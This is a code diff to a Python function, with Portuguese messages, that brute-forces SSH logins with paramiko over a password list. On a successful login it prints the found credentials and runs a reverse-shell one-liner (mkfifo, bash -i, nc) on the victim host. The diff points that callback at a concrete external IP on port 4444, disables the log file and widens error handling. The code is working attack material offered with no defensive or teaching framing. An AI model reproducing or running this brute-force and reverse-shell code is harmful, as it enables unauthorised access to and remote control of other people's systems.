@@ -9,26 +9,26 @@ def ssh_brute_force(host, username, passwordList):
         try:
             client = paramiko.SSHClient()
             client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-            client.connect(host, username=username, password=password)
+            client.connect(host, username=username, password=password, banner_timeout=200)
             
             horario = datetime.now().strftime("%d/%m/%Y às %H:%M:%S")
             mensagem = f"Autenticação SSH bem-sucedida! Usuário: {username}, Senha: {password} - {horario}"
 
-            with open("agent.log", "a", encoding="utf-8") as arquivo:
-                arquivo.write(f"{mensagem}\n")
+            #with open("agent.log", "a", encoding="utf-8") as arquivo:
+            #    arquivo.write(f"{mensagem}\n")
             
             print(mensagem)
 
-            comandoReverse = "mkfifo /tmp/f; cat /tmp/f | bash -i 2>&1 | nc 10.0.0.1 4444 > /tmp/f"
+            comandoReverse = "mkfifo /tmp/f; cat /tmp/f | bash -i 2>&1 | nc 26.197.53.155 4444 > /tmp/f"
             stdin, stdout, stderr = client.exec_command(comandoReverse)
             
             client.close()
             return host, password
-        except paramiko.AuthenticationException:
-            mensagem = f"Falha na autenticação SSH. Usuário: {username}, Senha: {password} - {horario}"
-            with open("agent.log", "a", encoding="utf-8") as arquivo:
-                arquivo.write(f"{mensagem}\n")
-            print(mensagem)
+        except Exception as e:
+            #e = f"Falha na autenticação SSH. Usuário: {username}, Senha: {password} - {horario}"
+            #with open("agent.log", "a", encoding="utf-8") as arquivo:
+            #    arquivo.write(f"{e}\n")
+            print(e)
             continue
     return None, None
 
